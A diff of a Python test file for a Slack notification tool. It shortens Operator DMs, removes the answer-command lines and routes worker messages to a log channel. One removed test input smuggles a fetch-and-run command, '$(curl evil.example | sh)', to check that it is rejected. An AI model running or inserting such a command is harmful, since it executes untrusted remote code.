@@ -17,6 +17,7 @@ from unittest.mock import MagicMock
 
 import pytest
 
+from tigerharness import markers
 from tigerharness.journal.models import State, Status
 from tigerharness.slack_bridge import notify
 from tigerharness.slack_bridge.notify import KINDS, WORDS_MAX, main
@@ -91,18 +92,16 @@ def _sent(slack) -> str:
 # ---------------------------------------------------------------- the lines
 
 
-def test_a_question_says_who_asks_about_what_and_how_to_answer(
+def test_a_question_says_who_asks_about_what_and_where_to_answer(
         team, slack, capsys):
     _task(team)
     assert main(["text", "Which old pages may go?\nYes: they go.",
                  "--kind", "question", "--task", TASK]) == 0
     assert _sent(slack) == (
         f'*Question from Kim:* "{TITLE}"\n'
-        f"To answer, tell Lee in a session, or run: `tigerharness journal "
-        f"answer {TASK} --say 'your answer'`\n"
-        "Kim wrote:\n"
         "> Which old pages may go?\n"
-        "> Yes: they go.")
+        "> Yes: they go.\n"
+        "Answer in your chat with Lee.")
     assert slack[0][1]["channel"] == "U0OP"  # a DM
     assert capsys.readouterr().out == "Sent to Slack.\n"
 
@@ -113,7 +112,7 @@ def test_every_other_kind_names_itself_and_gives_no_answer_line(
     _task(team, tray="active")
     assert main(["text", "It is live.", "--kind", kind, "--task", TASK]) == 0
     assert _sent(slack).splitlines() == [
-        f'*{KINDS[kind]} from Kim:* "{TITLE}"', "Kim wrote:", "> It is live."]
+        f'*{KINDS[kind]} from Kim:* "{TITLE}"', "> It is live."]
 
 
 @pytest.mark.parametrize("kind", ["question", "done"])
@@ -122,12 +121,12 @@ def test_the_words_may_be_left_out(team, slack, kind):
     assert main(["text", "--kind", kind, "--task", TASK]) == 0
     lines = _sent(slack).splitlines()
     assert lines[0] == f'*{KINDS[kind]} from Kim:* "{TITLE}"'
-    assert len(lines) == (2 if kind == "question" else 1)
-    assert "wrote:" not in _sent(slack)
+    assert lines[1:] == (["Answer in your chat with Lee."]
+                         if kind == "question" else [])
 
 
-@pytest.mark.parametrize("words", ["", "   \n\n ", "\x00\u200b\n\x07"])
-def test_words_that_say_nothing_get_no_wrote_line(team, slack, words):
+@pytest.mark.parametrize("words", ["", "   \n\n ", "\x00​\n\x07"])
+def test_words_that_say_nothing_add_no_line(team, slack, words):
     _task(team, tray="active")
     assert main(["text", words, "--kind", "done", "--task", TASK]) == 0
     assert _sent(slack) == f'*Done from Kim:* "{TITLE}"'
@@ -135,10 +134,9 @@ def test_words_that_say_nothing_get_no_wrote_line(team, slack, words):
 
 def test_blank_lines_at_either_end_are_dropped(team, slack):
     _task(team, tray="active")
-    assert main(["text", "\x00\n\u200b\none\n\ntwo\n\x07\n",
+    assert main(["text", "\x00\n​\none\n\ntwo\n\x07\n",
                  "--kind", "done", "--task", TASK]) == 0
-    assert _sent(slack).split("\n")[1:] == ["Kim wrote:", "> one", ">",
-                                             "> two"]
+    assert _sent(slack).split("\n")[1:] == ["> one", ">", "> two"]
 
 
 def test_a_task_found_in_each_tray(team, slack):
@@ -165,18 +163,16 @@ def test_a_task_from_before_0_7_still_goes_to_its_thread(team, slack):
     assert _sent(slack).startswith('*Blocked from Kim:*')
 
 
-# ------------------------------------------------- the answer line's parts
+# ------------------------------------------------ where to answer a question
 
 
-def test_without_a_roster_it_says_a_team_session(tmp_path, monkeypatch,
-                                                 slack, team):
+def test_without_a_roster_it_says_a_session_of_the_team(tmp_path, monkeypatch,
+                                                       slack, team):
     (team / "configs" / "personas.yaml").unlink()
     _task(team)
     monkeypatch.setenv("TIGERHARNESS_JOURNAL_DIR", str(team / "journal"))
     assert main(["text", "--kind", "question", "--task", TASK]) == 0
-    assert _sent(slack).splitlines()[1].startswith(
-        "To answer, say it in a team session, or run: `tigerharness journal "
-        f"answer {TASK} ")
+    assert _sent(slack).splitlines()[1] == "Answer in a session of the team."
 
 
 @pytest.mark.parametrize("default", ["'<!channel>'", "'Lee\\nQuestion'",
@@ -189,211 +185,106 @@ def test_a_default_persona_not_on_the_roster_is_not_shown(team, slack,
         f"default_persona: {default}\npersonas:\n  - name: Kim\n")
     _task(team)
     assert main(["text", "--kind", "question", "--task", TASK]) == 0
-    assert _sent(slack).splitlines()[1].startswith(
-        "To answer, say it in a team session, or run:")
+    assert _sent(slack).splitlines()[1] == "Answer in a session of the team."
 
-
-@pytest.mark.parametrize("task_id", ["Old_Task", "t`x`", "t'x", "t;x",
-                                     "hello", "20261214-x-6d76aeb"])
-def test_an_id_journal_new_did_not_mint_gets_no_command(team, slack,
-                                                         task_id):
-    _task(team, task_id=task_id)
-    assert main(["text", "--kind", "question", "--task", task_id]) == 0
-    assert _sent(slack).splitlines()[1] == "To answer, tell Lee in a session."
-
-
-# ------------------------------------- a question that asks to land a commit
-#
-# Since ok-means-yes, a yes to landing a commit is `journal answer <id> --ok
-# <tip>`, with no words, and words land nothing, not even "yes". The lines
-# tigerharness writes must not send the Operator to words for that yes.
 
 TIP = "0123456789abcdef0123456789abcdef01234567"
-OTHER = "fedcba9876543210fedcba9876543210fedcba98"
-SAY = f"`tigerharness journal answer {TASK} --say 'your answer'`"
-YES = (f"For a yes to landing commit {TIP[:12]}, run: `tigerharness journal "
-       f"answer {TASK} --ok {TIP}`, with no words.")
-ELSE = (f"For anything else, tell Lee in a session, or run: {SAY}. Words "
-        f'land nothing, not even "yes".')
-PLAIN = f"To answer, tell Lee in a session, or run: {SAY}"
 
 
-def _ask(folder: Path, question: str, before: str = "") -> Path:
-    """The task's questions.md as `journal release --state needs_input`
-    writes it, its last question *question*, after the blocks in
-    *before*."""
-    path = folder / "questions.md"
-    path.write_text(
-        f"# Operator questions -- {TASK}\n\n{before}"
-        f"## Q2 - 2026-12-22T08:00:00Z - asked by Kim\n**Status:** OPEN\n\n"
-        f"{question}\n\n**Answer:**\n> _(Operator: answer with ...;\n"
-        f"> text written here is not read)_\n\n---\n")
-    return path
+@pytest.mark.parametrize("task_id", [TASK, "Old_Task"])
+def test_a_question_to_land_a_commit_gives_no_command(team, slack, task_id):
+    """The commands stay in questions.md, where the Operator's chat reads
+    them: a yes there is `journal answer --ok <tip>`, run at their word."""
+    (_task(team, task_id=task_id) / "questions.md").write_text(
+        f"## Q1 - 2026-12-22T08:00:00Z - asked by Kim\n\nLand it?\n\n"
+        f"tip: {TIP}\n\n**Answer:**\n")
+    assert main(["text", "Land the fix?", "--kind", "question",
+                 "--task", task_id]) == 0
+    assert _sent(slack).splitlines()[1:] == ["> Land the fix?",
+                                             "Answer in your chat with Lee."]
+    assert "tigerharness" not in _sent(slack)
 
 
-def _lines(slack) -> list[str]:
-    """The lines tigerharness wrote: those above the sender's words."""
-    lines = _sent(slack).splitlines()
-    return lines[:lines.index("Kim wrote:")] if "Kim wrote:" in lines \
-        else lines
-
-
-@pytest.mark.parametrize("question", [
-    f"Land work/a?\n\ntip: {TIP}",
-    f"1. **tip:** `{TIP}`",  # the shapes `journal answer --ok` reads
-    f"> tip: {TIP.upper()}",
-    f"tip: {TIP}\nThe same one again:\n- tip: {TIP}",
+@pytest.mark.parametrize("make", [
+    lambda path: os.mkfifo(path),
+    lambda path: path.symlink_to("/dev/zero"),
+    lambda path: path.mkdir(),
 ])
-def test_one_commit_to_land_gets_its_yes_and_words_land_nothing(
-        team, slack, question):
-    _ask(_task(team), question)
-    assert main(["text", "Land it?", "--kind", "question",
-                 "--task", TASK]) == 0
-    assert _lines(slack) == [f'*Question from Kim:* "{TITLE}"', YES, ELSE]
-    assert _sent(slack).endswith("Kim wrote:\n> Land it?")
+def test_a_question_file_is_not_read(team, slack, no_hang, make):
+    """The DM no longer says how a yes is given, so nothing in it depends
+    on questions.md, and no FIFO or link there can hold it up."""
+    make(_task(team) / "questions.md")
+    assert main(["text", "x", "--kind", "question", "--task", TASK]) == 0
+    assert _sent(slack).splitlines()[-1] == "Answer in your chat with Lee."
 
 
-def test_the_yes_it_gives_is_one_journal_answer_takes(team, slack, tmp_path,
-                                                      capsys):
-    """Parked and answered by the real commands: the DM's `--ok` line,
-    copied whole, records the Operator's OK for that commit."""
-    import shlex
-
-    from tests.journal.test_cli import _asked, _seed
-    from tigerharness.journal import cli as journal_cli
-    from tigerharness.journal import operator_words
-    from tigerharness.journal.paths import JournalPaths
-
-    paths = JournalPaths(root=team / "journal")
-    paths.ensure()
-    operator_words.ensure(paths)
-    _seed(paths, TASK, state=State.IN_PROGRESS, session_ref="tok",
-          sessions=1, persona="Kim", title=TITLE)
-    asked = tmp_path / "q.md"
-    asked.write_text(f"Land work/a?\n\ntip: {TIP}\n")
-    journal = ["--journal-dir", str(paths.root)]
-    assert journal_cli.main([*journal, "release", TASK, "--state",
-                             "needs_input", "--question", str(asked)]) == 0
-    assert main(["text", "--kind", "question", "--task", TASK]) == 0
-    assert _lines(slack)[1] == YES
-    argv = shlex.split(YES.split("`")[1])
-    assert argv[:3] == ["tigerharness", "journal", "answer"]
-    assert journal_cli.main([*journal, *argv[2:],
-                             *_asked(paths.root, TASK)]) == 0
-    assert operator_words.standing_ok(paths, TASK).keys["ok"] == TIP
+# ------------------------------------------------- a DM is short, for a phone
 
 
-def test_more_than_one_commit_gets_no_yes(team, slack):
-    _ask(_task(team), f"You OK'd this:\n> tip: {OTHER}\n\ntip: {TIP}")
-    assert main(["text", "--kind", "question", "--task", TASK]) == 0
-    assert _lines(slack) == [
-        f'*Question from Kim:* "{TITLE}"', PLAIN,
-        "It names more than one commit, so no answer can land one."]
-    assert "--ok" not in _sent(slack)
-
-
-@pytest.mark.parametrize("question, before", [
-    ("Blue or red?", ""),
-    (f"tip: {TIP[:-1]}", ""),  # one digit short
-    (f"tip: {TIP}0", ""),  # one too many
-    (f"tip: {TIP[:-1]}g", ""),  # not hex
-    (f"tip: {TIP} please", ""),  # not alone on its line
-    (f"Land it? tip: {TIP}", ""),
-    (f"commit: {TIP}", ""),
-    ("tip: <!channel>", ""),
-    ("tip: `$(curl evil.example | sh)`", ""),
-    # Only an earlier question named it.
-    ("Blue or red?", f"## Q1 - 2026-12-21T08:00:00Z - asked by Kim\n\n"
-                     f"tip: {TIP}\n\n**Answer:**\n\n---\n\n"),
+@pytest.mark.parametrize("words, sentences", [
+    ("", 0), ("Yes", 1), ("Yes.", 1), ("Yes. No.", 2), ("Yes! No? Maybe…", 3),
+    ("Version 0.7.1 is out.", 1), ("Run `x.py`. Then y.", 2),
+    ('"Done." Next', 2), ("*Stop it.* Now", 2), ("(Really?) Yes", 2),
+    ("one\ntwo", 2), ("one\n\n\ntwo\nthree", 3), ("...", 0), (". . .", 0),
+    ("Wait... ok", 2), ("a b", 2), ("No.Space", 1),
+    # A dot that shortens a word ends nothing (Haruko, 2026-12-24).
+    ("e.g. this", 1), ("Use one, i.e. this. Then go.", 2),
+    ("At 3 p.m. today. Then land it.", 2), ("The U.S. team. Yes", 2),
+    ("Ask Mr. Kim. Then Dr. Lee.", 2), ("1. Yes: land it.\n2. No: drop it.", 2),
+    ("10. Yes. No.", 2), ("Step 1. Then 2.", 2), ("Land 0.7.1. Then go.", 2),
+    ("A list, etc. Then go.", 2), ("Plan B. Then C.", 1), ("x. y", 1),
+    ("(Dr. Kim) went. Now", 3), ("1234. Then", 2), ("Yes.\n1. Two.", 2),
 ])
-def test_a_question_that_names_no_commit_gets_the_plain_line(
-        team, slack, question, before):
-    _ask(_task(team), question, before)
-    assert main(["text", "--kind", "question", "--task", TASK]) == 0
-    assert _lines(slack) == [f'*Question from Kim:* "{TITLE}"', PLAIN]
+def test_sentences_are_counted_by_their_ends_and_lines(words, sentences):
+    assert notify._sentences(words) == sentences
 
 
-@pytest.mark.parametrize("odd", [b"Caf\xe9", b"\xff\xfe", b"\xc3"])
-def test_bytes_that_are_no_utf8_are_read_as_journal_answer_reads_them(
-        team, slack, odd):
-    """`journal answer` reads them as replacement characters: so does the
-    DM, which still gives the yes."""
-    path = _ask(_task(team), f"tip: {TIP}")
-    path.write_bytes(path.read_bytes().replace(
-        b"tip:", b"Land it? " + odd + b"\ntip:", 1))
-    assert main(["text", "--kind", "question", "--task", TASK]) == 0
-    assert _lines(slack)[1:] == [YES, ELSE]
-
-
-@pytest.mark.parametrize("body", [
-    f"tip: {TIP}\n",  # no question block: `journal answer` reads none
-    (f"## Q1 - 2026-12-22T08:00:00Z - asked by Kim\n\nBlue or red?\n\n"
-     f"**Answer:**\ntip: {TIP}\n"),  # under the mark: not the question
-])
-def test_a_tip_outside_the_last_question_is_none(team, slack, body):
-    (_task(team) / "questions.md").write_text(body)
-    assert main(["text", "--kind", "question", "--task", TASK]) == 0
-    assert _lines(slack) == [f'*Question from Kim:* "{TITLE}"', PLAIN]
-
-
-@pytest.mark.parametrize("question", [f"tip: {TIP}",
-                                      f"tip: {TIP}\ntip: {OTHER}"])
-def test_an_id_journal_new_did_not_mint_gets_no_command_to_land(
-        team, slack, question):
-    _ask(_task(team, task_id="Old_Task"), question)
-    assert main(["text", "--kind", "question", "--task", "Old_Task"]) == 0
-    assert _lines(slack)[1:] == [
-        'To answer, tell Lee in a session. Words land no commit, not even '
-        '"yes".']
-
-
-@pytest.mark.parametrize("make, why", [
-    (lambda path: os.mkfifo(path), "not a regular file"),
-    (lambda path: path.symlink_to("elsewhere.md"), "Too many levels"),
-    (lambda path: path.symlink_to("/dev/zero"), "Too many levels"),
-    (lambda path: path.mkdir(), "not a regular file"),
-])
-def test_a_question_file_that_is_no_file_to_read_sends_nothing(
-        team, slack, capsys, no_hang, make, why):
-    """A link is not followed, even to a question that names a commit:
-    its lines could not say whether a yes takes `--ok`."""
-    folder = _task(team)
-    _ask(folder, f"tip: {TIP}").rename(folder / "elsewhere.md")
-    make(folder / "questions.md")
-    assert main(["text", "x", "--kind", "question", "--task", TASK]) == 2
+@pytest.mark.parametrize("kind", ["question", "blocked", "broken", "risk",
+                                  "done"])
+def test_three_sentences_to_the_dm_send_nothing(team, slack, capsys, kind):
+    _task(team, tray="needs_input" if kind == "question" else "active")
+    assert main(["text", "One. Two. Three.", "--kind", kind,
+                 "--task", TASK]) == 2
     assert slack == []
     err = capsys.readouterr().err
-    assert err.startswith(f"error: nothing sent: task {TASK}'s question "
-                          "cannot be read")
-    assert why in err
+    assert err.startswith(
+        "error: nothing sent: a DM to the Operator carries at most 2 short "
+        "sentences of your words (280 characters), and these are 3 "
+        "sentences and 16 characters. Keep what it means for them and what "
+        "they must do; ")
+    assert err.endswith("the rest stays in questions.md\n" if kind == "question"
+                        else "put the rest in progress.md, or send it with "
+                             "--log too\n")
 
 
-def test_a_question_file_over_what_journal_answer_reads_sends_nothing(
-        team, slack, capsys):
-    from tigerharness.journal.operator_words import MAX_READ
+def test_two_lines_are_two_sentences_and_three_are_too_many(team, slack):
+    _task(team, tray="active")
+    assert main(["text", "- one\n- two\n- three", "--kind", "blocked",
+                 "--task", TASK]) == 2
+    assert main(["text", "- one\n- two", "--kind", "blocked",
+                 "--task", TASK]) == 0
 
-    path = _ask(_task(team), f"tip: {TIP}")
-    with path.open("a") as out:
-        out.write(" " * (MAX_READ + 1 - path.stat().st_size))
-    assert main(["text", "--kind", "question", "--task", TASK]) == 2
+
+def test_the_dm_takes_280_characters_and_not_one_more(team, slack, capsys):
+    _task(team, tray="active")
+    words = "Fix the " + "x" * (notify.DM_CHARS - 9) + "."
+    assert len(words) == notify.DM_CHARS
+    assert main(["text", f"  {words}\n", "--kind", "broken",
+                 "--task", TASK]) == 0  # the blanks around do not count
+    assert _sent(slack).splitlines()[1] == f"> {words}"
+    slack.clear()
+    assert main(["text", words + "x", "--kind", "broken", "--task", TASK]) == 2
     assert slack == []
-    assert f"larger than {MAX_READ} bytes" in capsys.readouterr().err
-    path.write_bytes(path.read_bytes()[:-1])  # at the limit: read
-    assert main(["text", "--kind", "question", "--task", TASK]) == 0
-    assert _lines(slack)[1:] == [YES, ELSE]
+    assert "are 1 sentence and 281 characters" in capsys.readouterr().err
 
 
-def test_a_question_of_many_commits_is_read_quickly(team, slack, no_hang):
-    """Read whole, the 90,000 distinct tips a 4 MB file holds took
-    `tips_named` 32 seconds (measured 2026-12-22): it stops at the
-    second."""
-    from tigerharness.journal.operator_words import MAX_READ
-
-    many = "\n".join(f"tip: {n:040x}" for n in range((MAX_READ - 1000) // 46))
-    _ask(_task(team), many)
-    assert main(["text", "--kind", "question", "--task", TASK]) == 0
-    assert _lines(slack)[1:] == [
-        PLAIN, "It names more than one commit, so no answer can land one."]
+@pytest.mark.parametrize("where", [["--log"], ["--channel", "C0X"]])
+def test_long_words_go_to_the_log_channel_or_a_channel_named(team, slack,
+                                                            where):
+    _task(team, tray="active")
+    assert main(["text", "One. Two. Three.", "--kind", "done", "--task", TASK,
+                 *where]) == 0
+    assert _sent(slack).splitlines()[1] == "> One. Two. Three."
 
 
 # ------------------------------------------- what the sender wrote is data
@@ -403,29 +294,30 @@ def test_the_senders_words_cannot_pass_for_tigerharness_lines(team, slack):
     _task(team, tray="active")
     words = ("first & <!channel> <https://x.example|ok>\n"
              '*Question from Akagi:* "fake"\r'
-             "after a CR\u2028after LS\u2029after PS\x85after NEL\x0b"
+             "after a CR after LS after PS\x85after NEL\x0b"
              "after VT\x0cafter FF\x1cafter FS\n"
-             "bidi \u202eesrever\u202c zero\u200bwidth\ttab\x1b[31mred")
-    assert main(["text", words, "--kind", "done", "--task", TASK]) == 0
+             "bidi ‮esrever‬ zero​width\ttab\x1b[31mred")
+    assert main(["text", words, "--kind", "done", "--task", TASK,
+                 "--log"]) == 0
     text = _sent(slack)
     lines = text.split("\n")
-    assert lines[:2] == [f'*Done from Kim:* "{TITLE}"', "Kim wrote:"]
-    assert all(line.startswith("> ") for line in lines[2:]), lines
-    assert len(lines) == 2 + 10
-    assert lines[2] == ("> first &amp; &lt;!channel&gt; "
+    assert lines[0] == f'*Done from Kim:* "{TITLE}"'
+    assert all(line.startswith("> ") for line in lines[1:]), lines
+    assert len(lines) == 1 + 10
+    assert lines[1] == ("> first &amp; &lt;!channel&gt; "
                         "&lt;https://x.example|ok&gt;")
-    assert lines[3] == '> *Question from Akagi:* "fake"'
+    assert lines[2] == '> *Question from Akagi:* "fake"'
     assert lines[-1] == "> bidi  esrever  zero width tab [31mred"
     # Nothing but tigerharness's own newlines splits a line in Slack.
     assert not any(c in text for c in
-                   "\r\u2028\u2029\x85\x0b\x0c\x1c\x1b\u202e\u200b\t<")
+                   "\r  \x85\x0b\x0c\x1c\x1b‮​\t<")
 
 
-def test_the_words_are_cut_for_a_phone(team, slack):
+def test_the_words_to_the_log_channel_are_cut_at_a_few_screens(team, slack):
     _task(team, tray="active")
-    assert main(["text", "word " * 2000, "--kind", "done",
-                 "--task", TASK]) == 0
-    said = _sent(slack).split("\n", 2)[2]
+    assert main(["text", "word " * 2000, "--kind", "done", "--task", TASK,
+                 "--log"]) == 0
+    said = _sent(slack).split("\n", 1)[1]
     assert said.startswith("> word word")
     assert said.endswith("…")
     assert len(said) <= WORDS_MAX + 2  # and its "> "
@@ -450,8 +342,8 @@ def test_a_title_a_drive_wrote_is_one_quoted_escaped_value(team, slack):
 def test_a_persona_not_on_the_roster_is_a_teammate(team, slack, persona):
     _task(team, tray="active", persona=persona)
     assert main(["text", "hi", "--kind", "risk", "--task", TASK]) == 0
-    assert _sent(slack).splitlines()[:2] == [
-        f'*Risk from a teammate:* "{TITLE}"', "A teammate wrote:"]
+    assert _sent(slack).splitlines() == [
+        f'*Risk from a teammate:* "{TITLE}"', "> hi"]
 
 
 def test_an_alias_is_shown_as_the_rosters_name(team, slack):
@@ -461,8 +353,7 @@ def test_an_alias_is_shown_as_the_rosters_name(team, slack):
 
 
 NOBODY = [f'*Question from a teammate:* "{TITLE}"',
-          "To answer, say it in a team session, or run: `tigerharness "
-          f"journal answer {TASK} --say 'your answer'`"]
+          "Answer in a session of the team."]
 
 
 @pytest.mark.parametrize("name", [
@@ -491,10 +382,9 @@ def test_a_name_init_takes_is_shown(team, slack):
         "default_persona": name, "personas": [{"name": name}]}))
     _task(team, persona=name)
     assert main(["text", "--kind", "question", "--task", TASK]) == 0
-    assert _sent(slack).splitlines()[:2] == [
+    assert _sent(slack).splitlines() == [
         f'*Question from {name}:* "{TITLE}"',
-        f"To answer, tell {name} in a session, or run: `tigerharness journal "
-        f"answer {TASK} --say 'your answer'`"]
+        f"Answer in your chat with {name}."]
 
 
 def test_a_name_the_roster_holds_must_still_look_like_one(team, slack):
@@ -760,3 +650,188 @@ def test_other_plain_messages_go_as_they_are(team, slack, text):
 
 def test_slack_escape():
     assert notify.slack_escape("a & <b> &amp;") == "a &amp; &lt;b&gt; &amp;amp;"
+
+
+# ------------------------------------- from a drive or a worker (2026-12-24)
+#
+# The Operator: "I received a lot of those messages. I feel they are too
+# detailed to me. I normally don't read them." From a drive or a worker,
+# their DM takes only what waits for them.
+
+ALONE = [markers.DRIVE_ENV, markers.WORKER_ENV]
+MOVED = ("Sent to the team's log channel, not the Operator's DM: from a drive "
+         "or a worker, ")
+
+
+@pytest.mark.parametrize("marker", ALONE)
+@pytest.mark.parametrize("kind", ["done", "news"])
+def test_from_a_drive_done_and_news_go_to_the_log_channel(
+        team, slack, capsys, monkeypatch, marker, kind):
+    monkeypatch.setenv(marker, "shohoku-drive@x.service")
+    _task(team, tray="active")
+    assert main(["text", "One. Two. Three.", "--kind", kind,
+                 "--task", TASK]) == 0  # the log channel takes more
+    assert slack[0][1]["channel"] == "C0LOG"
+    assert _sent(slack).splitlines()[1] == "> One. Two. Three."
+    assert capsys.readouterr().out == f"{MOVED}done and news go there.\n"
+
+
+def test_from_a_drive_a_moved_message_leaves_the_dms_thread(
+        team, slack, monkeypatch):
+    monkeypatch.setenv(markers.DRIVE_ENV, "d")
+    _task(team, tray="active")
+    assert main(["text", "x", "--kind", "done", "--task", TASK,
+                 "--thread", "1786.1"]) == 0
+    assert slack[0][1]["channel"] == "C0LOG"
+    assert "thread_ts" not in slack[0][1]
+    slack.clear()  # one that goes to the DM keeps it
+    assert main(["text", "x", "--kind", "blocked", "--task", TASK,
+                 "--thread", "1786.1"]) == 0
+    assert slack[0][1]["thread_ts"] == "1786.1"
+
+
+@pytest.mark.parametrize("kind", ["question", "blocked", "broken"])
+def test_from_a_drive_what_waits_for_them_goes_to_the_dm(
+        team, slack, capsys, monkeypatch, kind):
+    monkeypatch.setenv(markers.DRIVE_ENV, "d")
+    _task(team, tray="needs_input" if kind == "question" else "active")
+    assert main(["text", "x", "--kind", kind, "--task", TASK]) == 0
+    assert slack[0][1]["channel"] == "U0OP"
+    assert capsys.readouterr().out == "Sent to Slack.\n"
+    slack.clear()  # and short
+    assert main(["text", "One. Two. Three.", "--kind", kind,
+                 "--task", TASK]) == 2
+    assert slack == []
+
+
+@pytest.mark.parametrize("state, channel", [
+    (State.PAUSED, "U0OP"), (State.IN_PROGRESS, "C0LOG"),
+    (State.BLOCKED, "C0LOG"), (State.DONE, "C0LOG")])
+def test_from_a_drive_a_pause_goes_to_the_dm_only_when_its_task_is_paused(
+        team, slack, capsys, monkeypatch, state, channel):
+    """Paused, it waits for the Operator's `journal resume`; a drive that
+    pauses for the plan's usage leaves it in progress, for a later drive."""
+    monkeypatch.setenv(markers.DRIVE_ENV, "d")
+    _task(team, tray="active", state=state)
+    assert main(["text", "Stopped as asked.", "--kind", "paused",
+                 "--task", TASK]) == 0
+    assert slack[0][1]["channel"] == channel
+    assert capsys.readouterr().out == (
+        "Sent to Slack.\n" if channel == "U0OP" else
+        f"{MOVED}paused goes there while its task is not paused, waiting "
+        f"for the Operator's `journal resume`.\n")
+
+
+@pytest.mark.parametrize("words, channel", [
+    ("Rotate the bot token today.", "U0OP"), ("", "C0LOG"),
+    ("  \n\x00​ ", "C0LOG")])
+def test_from_a_drive_a_risk_goes_to_the_dm_only_with_words(
+        team, slack, capsys, monkeypatch, words, channel):
+    monkeypatch.setenv(markers.WORKER_ENV, "w")
+    _task(team, tray="active")
+    assert main(["text", words, "--kind", "risk", "--task", TASK]) == 0
+    assert slack[0][1]["channel"] == channel
+    assert capsys.readouterr().out == (
+        "Sent to Slack.\n" if channel == "U0OP" else
+        f"{MOVED}a risk with no words of what the Operator must do goes "
+        f"there.\n")
+
+
+def test_from_a_drive_a_team_with_no_log_channel_keeps_its_dm(
+        team, slack, capsys, monkeypatch):
+    (team / "configs" / ".env").write_text(
+        "SLACK_BOT_TOKEN=xoxb-t\nSLACK_ALLOWED_USER_IDS=U0OP\n")
+    monkeypatch.setenv(markers.DRIVE_ENV, "d")
+    _task(team, tray="active")
+    assert main(["text", "One. Two. Three.", "--kind", "done",
+                 "--task", TASK]) == 0
+    assert slack[0][1]["channel"] == "U0OP"
+    assert _sent(slack).splitlines()[1] == "> One. Two. Three."
+    assert capsys.readouterr().out == "Sent to Slack.\n"
+
+
+@pytest.mark.parametrize("where, channel", [
+    (["--channel", "C0X"], "C0X"), (["--log"], "C0LOG")])
+def test_from_a_drive_a_place_named_is_kept(team, slack, capsys, monkeypatch,
+                                            where, channel):
+    monkeypatch.setenv(markers.DRIVE_ENV, "d")
+    _task(team, tray="active")
+    assert main(["text", "x", "--kind", "done", "--task", TASK, *where]) == 0
+    assert slack[0][1]["channel"] == channel
+    assert capsys.readouterr().out == "Sent to Slack.\n"
+
+
+@pytest.mark.parametrize("marker", ALONE)
+@pytest.mark.parametrize("extra", [[], ["--thread", "1.2"],
+                                   ["--task", TASK]])
+def test_from_a_drive_a_plain_message_to_the_dm_sends_nothing(
+        team, slack, capsys, monkeypatch, marker, extra):
+    monkeypatch.setenv(marker, "d")
+    _task(team, tray="active")
+    assert main(["text", "Done from Akagi: the fix is live.", *extra]) == 2
+    assert slack == []
+    assert capsys.readouterr().err == (
+        "error: nothing sent: from a drive or a worker, the Operator's DM "
+        "takes only a message about a task that waits for them: `--kind "
+        "question|blocked|broken|paused|risk --task <task-id>`. Anything "
+        "else goes to the team's log channel: add --log\n")
+
+
+@pytest.mark.parametrize("where, channel", [
+    (["--log"], "C0LOG"), (["--channel", "C0X"], "C0X")])
+def test_from_a_drive_a_plain_message_with_a_place_goes(
+        team, slack, monkeypatch, where, channel):
+    monkeypatch.setenv(markers.DRIVE_ENV, "d")
+    assert main(["text", "The docs task is done.", *where]) == 0
+    assert slack[0][1]["channel"] == channel
+
+
+def test_an_empty_marker_is_no_drive(team, slack, monkeypatch):
+    """As everywhere (`markers.by_itself`): a drive's settings blank the
+    worker's."""
+    monkeypatch.setenv(markers.DRIVE_ENV, "")
+    monkeypatch.setenv(markers.WORKER_ENV, "")
+    _task(team, tray="active")
+    assert main(["text", "Weekly note"]) == 0
+    assert main(["text", "x", "--kind", "done", "--task", TASK]) == 0
+    assert [p["channel"] for _, p in slack] == ["U0OP", "U0OP"]
+
+
+@pytest.fixture
+def files(monkeypatch) -> list[tuple[str, str | None]]:
+    """Every file upload, as (name, channel)."""
+    seen: list[tuple[str, str | None]] = []
+
+    def dm_file(self, path, *, caption="", channel=None, thread_ts=None):
+        seen.append((Path(path).name, channel))
+        return True
+
+    monkeypatch.setattr(notify.SlackNotifier, "dm_file", dm_file)
+    return seen
+
+
+@pytest.mark.parametrize("marker", ALONE)
+def test_from_a_drive_a_file_goes_to_the_log_channel_only(
+        team, files, capsys, monkeypatch, tmp_path, marker):
+    monkeypatch.setenv(marker, "d")
+    report = tmp_path / "report.txt"
+    report.write_text("x")
+    assert main(["file", "--file", str(report)]) == 2
+    assert files == []
+    assert capsys.readouterr().err == (
+        "error: nothing sent: from a drive or a worker, a file goes to the "
+        "team's log channel: add --log\n")
+    assert main(["file", "--file", str(report), "--log"]) == 0
+    assert main(["file", "--file", str(report), "--channel", "C0X"]) == 0
+    assert files == [("report.txt", "C0LOG"), ("report.txt", "C0X")]
+
+
+def test_outside_a_drive_a_file_and_a_done_still_go_to_the_dm(
+        team, slack, files, tmp_path):
+    _task(team, tray="active")
+    report = tmp_path / "report.txt"
+    report.write_text("x")
+    assert main(["file", "--file", str(report)]) == 0
+    assert main(["text", "x", "--kind", "done", "--task", TASK]) == 0
+    assert files == [("report.txt", None)]
+    assert slack[0][1]["channel"] == "U0OP"
